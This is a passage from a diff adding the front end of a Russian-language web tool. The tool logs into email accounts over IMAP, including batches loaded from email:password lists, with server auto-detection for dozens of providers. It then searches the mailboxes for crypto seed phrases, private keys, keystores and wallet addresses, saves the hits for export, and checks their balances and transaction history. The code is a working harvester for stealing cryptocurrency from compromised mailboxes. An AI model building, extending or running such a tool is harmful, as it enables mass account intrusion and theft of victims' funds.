+                        <option value="all">Все</option>
+                        <option value="ETH">ETH</option>
+                        <option value="BTC">BTC</option>
+                        <option value="SOL">SOL</option>
+                        <option value="TRON">TRON</option>
+                        <option value="LTC">LTC</option>
+                        <option value="BCH">BCH</option>
+                        <option value="DOGE">DOGE</option>
+                        <option value="XRP">XRP</option>
+                        <option value="DASH">DASH</option>
+                    </select>
+                </div>
+            </div>
+            <div class="btn-row" style="margin-bottom:12px">
+                <button class="btn-primary" onclick="refreshDB()">🔄 Обновить</button>
+                <button class="btn-outline" onclick="exportDB('csv')">⬇️ CSV</button>
+                <button class="btn-outline" onclick="exportDB('json')">⬇️ JSON</button>
+                <button class="btn-outline" onclick="exportDB('txt')">⬇️ TXT</button>
+                <button class="btn-danger" onclick="clearDB()">🗑️ Очистить</button>
+            </div>
+            <div class="table-wrap">
+                <table id="db-table">
+                    <thead>
+                        <tr>
+                            <th>#</th>
+                            <th>Email</th>
+                            <th>Категория</th>
+                            <th>Тип</th>
+                            <th>Сеть</th>
+                            <th>Данные</th>
+                            <th>Папка</th>
+                            <th>Найдено</th>
+                            <th>Статус</th>
+                            <th></th>
+                        </tr>
+                    </thead>
+                    <tbody id="db-tbody">
+                        <tr><td colspan="10" class="empty-state">Нет данных</td></tr>
+                    </tbody>
+                </table>
+            </div>
+        </div>
+    </div>
+
+    <!-- ═══ TAB 6: ВАЛИДАТОР / БАЛАНС ═══ -->
+    <div class="tab-content">
+        <!-- Одна строка: все метрики + все валюты -->
+        <div style="display:flex;gap:10px;overflow-x:auto;padding-bottom:8px;margin-bottom:16px;flex-wrap:nowrap">
+            <div class="stat-card" style="min-width:110px;flex-shrink:0"><div class="stat-val" id="val-total">0</div><div class="stat-lbl">Адресов</div></div>
+            <div class="stat-card green" style="min-width:110px;flex-shrink:0"><div class="stat-val" id="val-nonzero">0</div><div class="stat-lbl">С транзакциями</div></div>
+            <div class="stat-card" style="min-width:110px;flex-shrink:0"><div class="stat-val" id="val-checked">0</div><div class="stat-lbl">Проверено</div></div>
+            <div class="stat-card red" style="min-width:110px;flex-shrink:0"><div class="stat-val" id="val-errors">0</div><div class="stat-lbl">Ошибок</div></div>
+            <div style="width:1px;background:var(--border);flex-shrink:0;margin:0 4px"></div>
+            <div class="stat-card yellow" style="min-width:110px;flex-shrink:0"><div class="stat-val" id="val-usd-total">$0</div><div class="stat-lbl">💵 USD ~</div></div>
+            <div class="stat-card yellow" style="min-width:100px;flex-shrink:0"><div class="stat-val" id="val-btc-bal">0</div><div class="stat-lbl">₿ BTC</div></div>
+            <div class="stat-card yellow" style="min-width:100px;flex-shrink:0"><div class="stat-val" id="val-eth-bal">0</div><div class="stat-lbl">Ξ ETH</div></div>
+            <div class="stat-card yellow" style="min-width:100px;flex-shrink:0"><div class="stat-val" id="val-trx-bal">0</div><div class="stat-lbl">TRX</div></div>
+            <div class="stat-card yellow" style="min-width:100px;flex-shrink:0"><div class="stat-val" id="val-ltc-bal">0</div><div class="stat-lbl">LTC</div></div>
+            <div class="stat-card yellow" style="min-width:100px;flex-shrink:0"><div class="stat-val" id="val-doge-bal">0</div><div class="stat-lbl">DOGE</div></div>
+            <div class="stat-card yellow" style="min-width:100px;flex-shrink:0"><div class="stat-val" id="val-xrp-bal">0</div><div class="stat-lbl">XRP</div></div>
+            <div class="stat-card yellow" style="min-width:100px;flex-shrink:0"><div class="stat-val" id="val-sol-bal">0</div><div class="stat-lbl">SOL</div></div>
+            <div class="stat-card yellow" style="min-width:100px;flex-shrink:0"><div class="stat-val" id="val-bch-bal">0</div><div class="stat-lbl">BCH</div></div>
+            <div class="stat-card yellow" style="min-width:100px;flex-shrink:0"><div class="stat-val" id="val-dash-bal">0</div><div class="stat-lbl">DASH</div></div>
+        </div>
+
+        <div class="grid-2">
+            <div class="panel">
+                <div class="panel-title">🔍 Источник адресов</div>
+                <div class="btn-row" style="margin-bottom:14px">
+                    <button class="btn-primary" onclick="valLoadFromDB()">📥 Загрузить из базы</button>
+                    <button class="btn-secondary" onclick="valClear()">🗑️ Очистить</button>
+                </div>
+                <div class="form-group">
+                    <label><input type="checkbox" id="val_keys_only"> Только валидация приватных ключей</label>
+                </div>
+                <div class="form-group">
+                    <label>Или вставьте адреса вручную (по одному на строку):</label>
+                    <textarea id="val-manual" rows="6" placeholder="1A1zP1eP5QGefi2DMPTfTL5SLmv7Divf...&#10;0xAbC123...&#10;TRzABC123..." style="width:100%;resize:vertical"></textarea>
+                </div>
+                <div class="btn-row">
+                    <button class="btn-outline" onclick="valAddManual()">➕ Добавить</button>
+                </div>
+
+                <div class="section-sep"></div>
+                <div class="form-group">
+                    <label>⏱ Задержка между запросами (мс)</label>
+                    <input type="number" id="val-delay" value="600" min="100" max="5000">
+                </div>
+                <div class="btn-row">
+                    <button class="btn-success" id="valStartBtn" onclick="valStart()">▶ Проверить транзакции</button>
+                    <button class="btn-danger" id="valStopBtn" onclick="valStop()" disabled>⏹ Стоп</button>
+                    <button class="btn-outline" onclick="valExportNonzero()">⬇️ Экспорт (с TX)</button>
+                </div>
+                <div class="progress-wrap mt-8">
+                    <div class="progress-bar"><div class="progress-fill" id="val-bar" style="width:0%"></div></div>
+                    <div class="progress-label" id="val-progress-lbl">—</div>
+                </div>
+            </div>
+
+            <div class="panel">
+                <div class="panel-title">📋 Лог проверки</div>
+                <div class="terminal" id="val-terminal" style="height:380px">
+                    <div class="t-line t-muted">Готов к проверке...</div>
+                </div>
+            </div>
+        </div>
+
+        <div class="panel">
+            <div class="panel-title flex gap-8">
+                💼 Результаты
+                <span class="ml-auto" style="font-size:.8em;color:var(--muted)">Зелёный = ненулевой баланс</span>
+            </div>
+            <div class="table-wrap">
+                <table id="val-table">
+                    <thead>
+                        <tr>
+                            <th>#</th>
+                            <th>Адрес</th>
+                            <th>Сеть</th>
+                            <th>Источник</th>
+                            <th>Баланс</th>
+                            <th>USD ~</th>
+                            <th>Транзакции</th>
+                            <th>Статус</th>
+                        </tr>
+                    </thead>
+                    <tbody id="val-tbody">
+                        <tr><td colspan="8" class="empty-state">Нет данных</td></tr>
+                    </tbody>
+                </table>
+            </div>
+        </div>
+    </div>
+
+    <!-- ═══ TAB 5: СТАТИСТИКА ═══ -->
+    <div class="tab-content">
+        <div class="stats-bar">
+            <div class="stat-card"><div class="stat-val" id="st-accounts">0</div><div class="stat-lbl">Аккаунтов</div></div>
+            <div class="stat-card green"><div class="stat-val" id="st-done">0</div><div class="stat-lbl">Завершено</div></div>
+            <div class="stat-card yellow"><div class="stat-val" id="st-found">0</div><div class="stat-lbl">Найдено</div></div>
+            <div class="stat-card red"><div class="stat-val" id="st-err">0</div><div class="stat-lbl">Ошибок</div></div>
+            <div class="stat-card"><div class="stat-val" id="st-emails">0</div><div class="stat-lbl">Писем просм.</div></div>
+            <div class="stat-card"><div class="stat-val" id="st-rate">0%</div><div class="stat-lbl">Успешность</div></div>
+        </div>
+
+        <div class="grid-2">
+            <div class="panel">
+                <div class="panel-title">📈 Процессы (реальное время)</div>
+                <div class="terminal" id="stats-terminal" style="height:300px">
+                    <div class="t-line t-muted">Waiting for activity...</div>
+                </div>
+            </div>
+            <div class="panel">
+                <div class="panel-title">📊 По типам</div>
+                <div id="type-chart" style="padding:10px">
+                    <div class="empty-state">Данных пока нет</div>
+                </div>
+            </div>
+        </div>
+
+        <div class="panel">
+            <div class="panel-title">📋 Текущий процесс</div>
+            <div id="current-process" style="font-size:.88em;color:var(--muted)">Нет активных сканирований</div>
+            <div class="progress-wrap mt-8">
+                <div class="progress-bar"><div class="progress-fill" id="scan-progress" style="width:0%"></div></div>
+                <div class="progress-label" id="scan-progress-label">—</div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<script>
+const socket = io();
+let autoScroll = true;
+let batchRunning = false;
+let batchAccounts = [];
+let batchIndex = 0;
+let foundCount = 0;
+let allDbItems = [];
+
+// ── TABS ─────────────────────────────────────────────────────────────
+function switchTab(i) {
+    document.querySelectorAll('.tab-btn').forEach((b,j) => b.classList.toggle('active', i===j));
+    document.querySelectorAll('.tab-content').forEach((c,j) => c.classList.toggle('active', i===j));
+    if (i === 3) refreshDB();
+    if (i === 4) valRefreshStats();
+    if (i === 5) socket.emit('getStats');
+}
+
+// ── FILTER UI ────────────────────────────────────────────────────────
+function updateFilterUI() {
+    const mode = document.querySelector('input[name="filterMode"]:checked').value;
+    document.getElementById('filter-range').style.display = mode === 'range' ? 'block' : 'none';
+    document.getElementById('filter-count').style.display = mode === 'count' ? 'block' : 'none';
+}
+
+// ── FORM HELPERS ─────────────────────────────────────────────────────
+const ALL_SEARCH_IDS = ['s_seeds','s_keys','s_ctx','s_xprv','s_pem','s_mini','s_bip38','s_keystore','s_solkp','s_b64','s_wif','s_json','s_addr','s_btc','s_btc32','s_tron','s_ltc','s_bch','s_doge','s_xrp','s_dash','s_sol'];
+function selectAll() {
+    ALL_SEARCH_IDS.forEach(id => document.getElementById(id).checked = true);
+}
+function resetOpts() {
+    ALL_SEARCH_IDS.forEach(id => document.getElementById(id).checked = false);
+    document.getElementById('opt_validate').checked = true;
+    document.getElementById('opt_case').checked = false;
+}
+
+function validateRegex() {
+    const val = document.getElementById('search_pattern').value;
+    const el = document.getElementById('regex_error');
+    if (!val) { el.textContent = ''; return true; }
+    try { new RegExp(val); el.textContent = ''; return true; }
+    catch(e) { el.textContent = '⚠ ' + e.message; return false; }
+}
+document.getElementById('search_pattern').addEventListener('input', validateRegex);
+
+// ── IMAP AUTO-DETECT ─────────────────────────────────────────────────
+const IMAP_MAP = {
+    // ── онлайн.de (основной) ──
+    'online.de':       { host: 'imap.online.de',            port: 993 },
+    'onlayn.de':       { host: 'imap.online.de',            port: 993 },
+    // ── Google ──
+    'gmail.com':       { host: 'imap.gmail.com',            port: 993 },
+    'googlemail.com':  { host: 'imap.gmail.com',            port: 993 },
+    // ── Microsoft ──
+    'outlook.com':     { host: 'outlook.office365.com',     port: 993 },
+    'hotmail.com':     { host: 'outlook.office365.com',     port: 993 },
+    'hotmail.de':      { host: 'outlook.office365.com',     port: 993 },
+    'live.com':        { host: 'outlook.office365.com',     port: 993 },
+    'live.de':         { host: 'outlook.office365.com',     port: 993 },
+    'msn.com':         { host: 'outlook.office365.com',     port: 993 },
+    // ── Yahoo ──
+    'yahoo.com':       { host: 'imap.mail.yahoo.com',       port: 993 },
+    'yahoo.de':        { host: 'imap.mail.yahoo.com',       port: 993 },
+    'ymail.com':       { host: 'imap.mail.yahoo.com',       port: 993 },
+    // ── Немецкие ──
+    'gmx.de':          { host: 'imap.gmx.net',              port: 993 },
+    'gmx.net':         { host: 'imap.gmx.net',              port: 993 },
+    'gmx.at':          { host: 'imap.gmx.net',              port: 993 },
+    'gmx.com':         { host: 'imap.gmx.com',              port: 993 },
+    'web.de':          { host: 'imap.web.de',               port: 993 },
+    't-online.de':     { host: 'secureimap.t-online.de',    port: 993 },
+    'freenet.de':      { host: 'mx.freenet.de',             port: 993 },
+    'arcor.de':        { host: 'imap.arcor.de',             port: 993 },
+    'vodafone.de':     { host: 'imap.arcor.de',             port: 993 },
+    'kabelbw.de':      { host: 'imap.kabelbw.de',           port: 993 },
+    'kabelmail.de':    { host: 'imap.kabelmail.de',         port: 993 },
+    'alice.de':        { host: 'imap.alice.de',             port: 993 },
+    'o2online.de':     { host: 'imap.o2online.de',          port: 993 },
+    'einsundeins.de':  { host: 'imap.1und1.de',             port: 993 },
+    '1und1.de':        { host: 'imap.1und1.de',             port: 993 },
+    // ── Российские ──
+    'mail.ru':         { host: 'imap.mail.ru',              port: 993 },
+    'inbox.ru':        { host: 'imap.mail.ru',              port: 993 },
+    'list.ru':         { host: 'imap.mail.ru',              port: 993 },
+    'bk.ru':           { host: 'imap.mail.ru',              port: 993 },
+    'yandex.ru':       { host: 'imap.yandex.ru',            port: 993 },
+    'ya.ru':           { host: 'imap.yandex.ru',            port: 993 },
+    'yandex.com':      { host: 'imap.yandex.com',           port: 993 },
+    'rambler.ru':      { host: 'imap.rambler.ru',           port: 993 },
+    // ── Apple ──
+    'icloud.com':      { host: 'imap.mail.me.com',          port: 993 },
+    'me.com':          { host: 'imap.mail.me.com',          port: 993 },
+    'mac.com':         { host: 'imap.mail.me.com',          port: 993 },
+    // ── Прочие европейские ──
+    'libero.it':       { host: 'imapmail.libero.it',        port: 993 },
+    'virgilio.it':     { host: 'imapmail.libero.it',        port: 993 },
+    'orange.fr':       { host: 'imap.orange.fr',            port: 993 },
+    'laposte.net':     { host: 'imap.laposte.net',          port: 993 },
+    'sfr.fr':          { host: 'imap.sfr.fr',               port: 993 },
+    'free.fr':         { host: 'imap.free.fr',              port: 993 },
+    'wanadoo.fr':      { host: 'imap.wanadoo.fr',           port: 993 },
+    'btinternet.com':  { host: 'imap.btinternet.com',       port: 993 },
+    'sky.com':         { host: 'imap.sky.com',              port: 993 },
+    'virgin.net':      { host: 'imap.ntlworld.com',         port: 993 },
+    'ntlworld.com':    { host: 'imap.ntlworld.com',         port: 993 },
+    'talktalk.net':    { host: 'imap.talktalk.net',         port: 993 },
+    'wp.pl':           { host: 'imap.wp.pl',                port: 993 },
+    'onet.pl':         { host: 'imap.poczta.onet.pl',       port: 993 },
+    'interia.pl':      { host: 'poczta.interia.pl',         port: 993 },
+    'seznam.cz':       { host: 'imap.seznam.cz',            port: 993 },
+    'centrum.cz':      { host: 'imap.centrum.cz',           port: 993 },
+    'post.cz':         { host: 'imap.post.cz',              port: 993 },
+    'ukr.net':         { host: 'imap.ukr.net',              port: 993 },
+    'i.ua':            { host: 'imap.i.ua',                 port: 993 },
+    'meta.ua':         { host: 'imap.meta.ua',              port: 993 },
+    'protonmail.com':  { host: '127.0.0.1',                 port: 1143 },
+    'pm.me':           { host: '127.0.0.1',                 port: 1143 },
+    'zoho.com':        { host: 'imap.zoho.com',             port: 993 },
+    'aol.com':         { host: 'imap.aol.com',              port: 993 },
+};
+
+function autoDetectImap(emailVal) {
+    const domain = (emailVal.split('@')[1] || '').toLowerCase().trim();
+    if (!domain) return;
+    const cfg = IMAP_MAP[domain];
+    const badge = document.getElementById('imap_auto_badge');
+    if (cfg) {
+        document.getElementById('imap_server').value = cfg.host;
+        document.getElementById('imap_port').value   = cfg.port;
+        badge.style.display = 'inline';
+    } else {
+        // Fallback: guess imap.<domain>
+        document.getElementById('imap_server').value = 'imap.' + domain;
+        document.getElementById('imap_port').value   = 993;
+        badge.style.display = 'none';
+    }
+}
+
+document.getElementById('email').addEventListener('blur', e => autoDetectImap(e.target.value.trim()));
+
+function updateStartButton() {
+    const email = document.getElementById('email').value.trim();
+    const pass  = document.getElementById('password').value.trim();
+    document.getElementById('startBtn').disabled = !(email && pass);
+}
+['email','password'].forEach(id => document.getElementById(id).addEventListener('input', updateStartButton));
+
+// ── TERMINAL ─────────────────────────────────────────────────────────
+function termLog(level, msg, termId = 'terminal') {
+    const t = document.getElementById(termId);
+    const ts = new Date().toLocaleTimeString('ru', {hour12:false});
+    const line = document.createElement('div');
+    line.className = 't-line';
+    line.innerHTML = `<span class="t-ts">${ts}</span><span class="t-${level}">${escHtml(msg)}</span>`;
+    t.appendChild(line);
+    if (autoScroll) t.scrollTop = t.scrollHeight;
+    // Mirror to stats terminal
+    if (termId === 'terminal') {
+        const st = document.getElementById('stats-terminal');
+        const l2 = line.cloneNode(true);
+        st.appendChild(l2);
+        st.scrollTop = st.scrollHeight;
+    }
+}
+function clearTerminal() { document.getElementById('terminal').innerHTML = ''; }
+function toggleAutoScroll() { autoScroll = !autoScroll; }
+function escHtml(s) { return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+
+// ── SCAN ─────────────────────────────────────────────────────────────
+function startScan() {
+    if (!validateRegex()) return;
+    const filterMode = document.querySelector('input[name="filterMode"]:checked').value;
+    const emailCount = filterMode === 'count'
+        ? parseInt(document.getElementById('count_value').value) || 0
+        : parseInt(document.getElementById('email_count').value) || 0;
+
+    const data = {
+        email:       document.getElementById('email').value.trim(),
+        password:    document.getElementById('password').value,
+        imapServer:  document.getElementById('imap_server').value.trim(),
+        imapPort:    document.getElementById('imap_port').value,
+        folders:     document.getElementById('email_folders').value,
+        threadsCount: parseInt(document.getElementById('threads_count').value) || 3,
+        emailCount:  emailCount,
+        customPattern: document.getElementById('search_pattern').value.trim(),
+        searchTypes: {
+            seeds:           document.getElementById('s_seeds').checked,
+            privateKeys:     document.getElementById('s_keys').checked,
+            contextPrivKeys: document.getElementById('s_ctx').checked,
+            xprvKeys:        document.getElementById('s_xprv').checked,
+            pemKeys:         document.getElementById('s_pem').checked,
+            miniKeys:        document.getElementById('s_mini').checked,
+            bip38Keys:       document.getElementById('s_bip38').checked,
+            keystoreJson:    document.getElementById('s_keystore').checked,
+            solKeypair:      document.getElementById('s_solkp').checked,
+            base64Keys:      document.getElementById('s_b64').checked,
+            wifKeys:         document.getElementById('s_wif').checked,
+            jsonKeys:        document.getElementById('s_json').checked,
+            addresses:       document.getElementById('s_addr').checked,
+            btcAddresses:    document.getElementById('s_btc').checked,
+            btcBech32:       document.getElementById('s_btc32').checked,
+            tronAddresses:   document.getElementById('s_tron').checked,
+            ltcAddresses:    document.getElementById('s_ltc').checked,
+            bchAddresses:    document.getElementById('s_bch').checked,
+            dogeAddresses:   document.getElementById('s_doge').checked,
+            xrpAddresses:    document.getElementById('s_xrp').checked,
+            dashAddresses:   document.getElementById('s_dash').checked,
+            solAddresses:    document.getElementById('s_sol').checked,
+        },
+        options: {
+            validateFound: document.getElementById('opt_validate').checked,
+            caseSensitive: document.getElementById('opt_case').checked,
+            checkTransactions: document.getElementById('opt_tx').checked,
+        },
+        dateFilterMode: filterMode,
+        dateStart: filterMode === 'range' ? document.getElementById('date_start').value : null,
+        dateEnd:   filterMode === 'range' ? document.getElementById('date_end').value : null,
+        countMode: document.getElementById('count_mode').value || 'from_end',
+        countValue: parseInt(document.getElementById('count_value').value) || 100,
+        bypassConfig: getBypassConfig()
+    };
+
+    document.getElementById('startBtn').disabled = true;
+    document.getElementById('stopBtn').style.display = 'inline-block';
+    document.getElementById('stopBtn').disabled = false;
+    document.getElementById('hdr-status').textContent = '🔍 Сканирование…';
+    addStatus('info', `▶ Запуск сканирования: ${data.email}`);
+    socket.emit('startScan', data);
+}
+
+function stopScan() {
+    document.getElementById('stopBtn').disabled = true;
+    addStatus('warn', '⏹ Отправка запроса на остановку...');
+    socket.emit('stopScan');
+}
+
+function checkEmailOnline() {
+    const email = document.getElementById('email').value.trim();
+    if (!email) return;
+    addStatus('info', `🔍 Проверка: ${email}`);
+    socket.emit('checkEmail', { email });
+}
+
+// ── STATUS FEED ───────────────────────────────────────────────────────
+function addStatus(type, msg) {
+    const f = document.getElementById('scan_status');
+    const d = document.createElement('div');
+    d.className = `s-item s-${type}`;
+    d.textContent = msg;
+    f.appendChild(d);
+    f.scrollTop = f.scrollHeight;
+    // Keep max 100
+    while (f.children.length > 100) f.removeChild(f.firstChild);
+}
+
+// ── FOUND FEED ────────────────────────────────────────────────────────
+function addFound(type, preview) {
+    const f = document.getElementById('found-feed');
+    if (f.querySelector('.empty-state')) f.innerHTML = '';
+    const d = document.createElement('div');
+    d.style.cssText = 'padding:4px 0;border-bottom:1px solid var(--border)';
+    d.innerHTML = `<span class="tag tag-${type.toLowerCase()}">${escHtml(type)}</span> <span style="color:var(--text)">${escHtml(preview)}</span>`;
+    f.prepend(d);
+    while (f.children.length > 50) f.removeChild(f.lastChild);
+}
+
+// ── SOCKET EVENTS ─────────────────────────────────────────────────────
+socket.on('terminalLog', d => {
+    termLog(d.level, d.msg);
+});
+
+socket.on('scanStatus', d => {
+    addStatus('info', d.message);
+    document.getElementById('hdr-status').textContent = d.message.substring(0,40);
+});
+
+socket.on('foundData', d => {
+    foundCount++;
+    addFound(d.type, d.preview);
+    addStatus('success', `✓ ${d.type}: ${d.preview}`);
+});
+
+socket.on('scanComplete', d => {
+    addStatus('success', `✅ Завершено. Найдено: ${d.foundCount}`);
+    document.getElementById('hdr-status').textContent = `✅ Найдено: ${d.foundCount}`;
+    document.getElementById('startBtn').disabled = false;
+    document.getElementById('stopBtn').style.display = 'none';
+    updateStartButton();
+    if (batchRunning) processBatchNext(d.foundCount, null);
+});
+
+socket.on('scanError', d => {
+    addStatus('error', `❌ ${d.message}`);
+    termLog('error', `❌ ${d.message}`);
+    document.getElementById('hdr-status').textContent = '❌ Ошибка';
+    document.getElementById('startBtn').disabled = false;
+    document.getElementById('stopBtn').style.display = 'none';
+    updateStartButton();
+    if (batchRunning) processBatchNext(0, d.message);
+});
+
+socket.on('updateStats', d => {
+    const s = d.stats;
+    ['s-total','st-accounts'].forEach(id => set(id, s.totalAccounts));
+    ['s-done','st-done'].forEach(id => set(id, s.completedAccounts));
+    ['s-found','st-found'].forEach(id => set(id, s.totalFound));
+    ['s-errors','st-err'].forEach(id => set(id, s.errorsCount));
+    ['s-emails','st-emails'].forEach(id => set(id, s.emailsScanned));
+    ['s-rate','st-rate'].forEach(id => set(id, s.successRate + '%'));
+
+    const cp = document.getElementById('current-process');
+    const lbl = document.getElementById('scan-current-label');
+    if (s.currentEmail) {
+        cp.innerHTML = `<strong style="color:var(--accent)">${escHtml(s.currentEmail)}</strong> — папка: <em>${escHtml(s.currentFolder || '...')}</em>`;
+        lbl.textContent = s.currentEmail;
+    } else {
+        cp.textContent = 'Нет активных сканирований';
+        lbl.textContent = '';
+    }
+});
+
+socket.on('emailCheckResult', d => {
+    addStatus(d.isOnline ? 'success' : 'warn', `${d.isOnline ? '✓' : '⚠️'} ${d.email}: ${d.isOnline ? 'домен найден' : 'домен не найден'}`);
+});
+
+socket.on('emailListLoaded', d => {
+    batchAccounts = d.accounts;
+    set('b-total', d.count);
+    set('b-done', 0);
+    set('b-errors', 0);
+    set('b-progress', '0%');
+    document.getElementById('b-bar').style.width = '0%';
+    document.getElementById('batchStartBtn').disabled = false;
+    addBatchLog('success', `✓ Загружено ${d.count} аккаунтов`);
+});
+
+socket.on('databaseStats', d => {
+    set('db-total', d.totalRecords);
+    const bc = d.byCategory || {};
+    set('db-seeds', bc['Seed Phrase'] || 0);
+    set('db-keys', bc['Private Key'] || 0);
+    set('db-addrs', bc['Address'] || 0);
+    const other = bc['Other'] || 0;
+    set('db-other', other);
+    const chartSource = d.byType || d.byCategory || {};
+    renderTypeChart(chartSource);
+    if (d.items) renderTable(d.items);
+});
+
+function set(id, val) {
+    const el = document.getElementById(id);
+    if (el) el.textContent = val;
+}
+
+// ── DATABASE ──────────────────────────────────────────────────────────
+function refreshDB() {
+    socket.emit('getDatabaseStats');
+}
+
+function renderTable(items) {
+    allDbItems = items;
+    filterTable();
+}
+
+function filterTable() {
+    const q = (document.getElementById('db-search').value || '').toLowerCase();
+    const items = q ? allDbItems.filter(i =>
+        (i.email||'').toLowerCase().includes(q) ||
+        (i.type||'').toLowerCase().includes(q) ||
+        (i.category||'').toLowerCase().includes(q) ||
+        (i.network||'').toLowerCase().includes(q) ||
+        (i.data||'').toLowerCase().includes(q)
+    ) : allDbItems;
+
+    const tbody = document.getElementById('db-tbody');
+    if (!items.length) {
+        tbody.innerHTML = '<tr><td colspan="8" class="empty-state">Нет данных</td></tr>';
+        return;
+    }
+    tbody.innerHTML = items.map((item, i) => `
+        <tr>
+            <td>${i + 1}</td>
+            <td>${escHtml(item.email || '')}</td>
+            <td>${escHtml(item.category || '')}</td>
+            <td><span class="tag tag-${(item.type||'').toLowerCase()}">${escHtml(item.type || '')}</span></td>
+            <td>${escHtml(item.network || '')}</td>
+            <td><code style="word-break:break-all">${escHtml((item.data||'').substring(0,60))}${item.data?.length > 60 ? '…' : ''}</code>
+                <button class="copy-btn" onclick="copyText('${escHtml(item.data||'')}')">📋</button></td>
+            <td>${escHtml(item.sourceFolder || '')}</td>
+            <td>${item.foundAt ? new Date(item.foundAt).toLocaleString('ru') : ''}</td>
+            <td><span style="color:var(--green);font-size:.8em">${escHtml(item.status||'')}</span></td>
+            <td><button class="copy-btn" onclick="copyText('${escHtml(item.data||'')}')">Копировать</button></td>
+        </tr>`).join('');
+}
+
+function exportDB(fmt) { window.location.href = '/app/database/export?format=' + (fmt || 'csv'); }
+function clearDB() {
+    if (!confirm('Удалить все данные из базы?')) return;
+    fetch('/app/database/clear', { method: 'POST' })
+        .then(r => r.json()).then(() => { allDbItems = []; renderTable([]); refreshDB(); });
+}
+
+function copyText(text) {
+    navigator.clipboard.writeText(text).catch(() => {
+        const ta = document.createElement('textarea');
+        ta.value = text; document.body.appendChild(ta);
+        ta.select(); document.execCommand('copy'); document.body.removeChild(ta);
+    });
+}
+
+// ── TYPE CHART ────────────────────────────────────────────────────────
+function renderTypeChart(byType) {
+    const container = document.getElementById('type-chart');
+    const total = Object.values(byType).reduce((a, b) => a + Number(b), 0);
+    if (!total) { container.innerHTML = '<div class="empty-state">Данных пока нет</div>'; return; }
+    const colors = {
+        'Seed Phrase': 'var(--green)', 'Private Key': 'var(--red)', 'Address': 'var(--accent)', 'Other': 'var(--muted)',
+        seeds: 'var(--green)', privateKeys: 'var(--red)', addresses: 'var(--accent)',
+        btcAddresses: '#f7931a', btcBech32: '#e8820c', tronAddresses: '#ff060a',
+        wifKeys: 'var(--yellow)', jsonKeys: '#a78bfa', custom: '#ff8c00'
+    };
+    container.innerHTML = Object.entries(byType).map(([type, count]) => {
+        const pct = Math.round((Number(count) / total) * 100);
+        const color = colors[type] || 'var(--muted)';
+        return `<div style="margin-bottom:12px">
+            <div style="display:flex;justify-content:space-between;margin-bottom:4px;font-size:.85em">
+                <span style="color:${color}">${type}</span>
+                <span style="color:var(--muted)">${count} (${pct}%)</span>
+            </div>
+            <div style="height:8px;background:var(--border);border-radius:4px;overflow:hidden">
+                <div style="width:${pct}%;height:100%;background:${color};border-radius:4px;transition:width .5s"></div>
+            </div>
+        </div>`;
+    }).join('');
+}
+
+// ── BATCH ─────────────────────────────────────────────────────────────
+function handleFile(e) {
+    const file = e.target.files[0];
+    if (file) document.getElementById('file-name').textContent = `📄 ${file.name} (${(file.size/1024).toFixed(1)} KB)`;
+}
+
+function loadEmailList() {
+    const file = document.getElementById('emailListFile').files[0];
+    if (!file) { addBatchLog('error', '❌ Выберите файл'); return; }
+    const reader = new FileReader();
+    reader.onload = e => socket.emit('uploadEmailList', { content: e.target.result });
+    reader.readAsText(file);
+}
+
+function startBatch() {
+    if (!batchAccounts.length) return;
+    batchRunning = true;
+    batchIndex = 0;
+    set('b-done', 0); set('b-errors', 0); set('b-progress', '0%');
+    document.getElementById('b-bar').style.width = '0%';
+    document.getElementById('batchStartBtn').disabled = true;
+    document.getElementById('batchStopBtn').disabled = false;
+    addBatchLog('info', '▶ Batch-сканирование начато');
+    processBatchNext(0, null, true);
+}
+
+function processBatchNext(prevFound, prevErr, first = false) {
+    if (!batchRunning) return;
+
+    if (!first) {
+        if (prevErr) {
+            const errs = parseInt(document.getElementById('b-errors').textContent) + 1;
+            set('b-errors', errs);
+            addBatchLog('error', `❌ ${batchAccounts[batchIndex]?.email}: ${prevErr}`);
+            if (document.getElementById('batch_stop_on_error').checked) { stopBatch(); return; }
+            addBatchLog('info', `➡️ Продолжаем следующий аккаунт`);
+        } else {
+            addBatchLog('success', `✓ ${batchAccounts[batchIndex]?.email} — найдено: ${prevFound}`);
+        }
+        batchIndex++;
+    }
+
+    const total = batchAccounts.length;
+    if (batchIndex >= total) {
+        batchRunning = false;
+        document.getElementById('batchStopBtn').disabled = true;
+        document.getElementById('batchStartBtn').disabled = false;
+        addBatchLog('success', `✅ Batch завершён. Обработано: ${total}/${total}`);
+        set('b-progress', '100%');
+        document.getElementById('b-bar').style.width = '100%';
+        return;
+    }
+
+    const done = batchIndex;
+    set('b-done', done);
+    const pct = total > 0 ? Math.round((done / total) * 100) : 0;
+    set('b-progress', pct + '%');
+    document.getElementById('b-bar').style.width = pct + '%';
+
+    const acc = batchAccounts[batchIndex];
+    const delay = (parseInt(document.getElementById('batch_delay').value) || 0) * 1000;
+    addBatchLog('info', `⏳ [${batchIndex+1}/${total}] ${acc.email}`);
+
+    const maxEmails = parseInt(document.getElementById('batch_max_emails').value) || 0;
+    const ds = document.getElementById('batch_date_start').value;
+    const de = document.getElementById('batch_date_end').value;
+    const filterMode = (ds || de) ? 'range' : 'none';
+
+    setTimeout(() => {
+        // Per-account IMAP auto-detection
+        const accDomain = (acc.email.split('@')[1] || '').toLowerCase();
+        const accImap = IMAP_MAP[accDomain] || { host: 'imap.' + accDomain, port: 993 };
+        socket.emit('startScan', {
+            email: acc.email, password: acc.password,
+            imapServer: accImap.host,
+            imapPort: String(accImap.port),
+            folders: document.getElementById('email_folders').value || 'INBOX',
+            threadsCount: parseInt(document.getElementById('batch_concurrent').value) || 3,
+            emailCount: maxEmails,
+            countMode: 'from_end',
+            dateFilterMode: filterMode,
+            dateStart: ds || null, dateEnd: de || null,
+            searchTypes: {
+                seeds:           document.getElementById('s_seeds').checked,
+                privateKeys:     document.getElementById('s_keys').checked,
+                contextPrivKeys: document.getElementById('s_ctx').checked,
+                xprvKeys:        document.getElementById('s_xprv').checked,
+                pemKeys:         document.getElementById('s_pem').checked,
+                miniKeys:        document.getElementById('s_mini').checked,
+                bip38Keys:       document.getElementById('s_bip38').checked,
+                keystoreJson:    document.getElementById('s_keystore').checked,
+                solKeypair:      document.getElementById('s_solkp').checked,
+                base64Keys:      document.getElementById('s_b64').checked,
+                wifKeys:         document.getElementById('s_wif').checked,
+                jsonKeys:        document.getElementById('s_json').checked,
+                addresses:       document.getElementById('s_addr').checked,
+                btcAddresses:    document.getElementById('s_btc').checked,
+                btcBech32:       document.getElementById('s_btc32').checked,
+                tronAddresses:   document.getElementById('s_tron').checked,
+                ltcAddresses:    document.getElementById('s_ltc').checked,
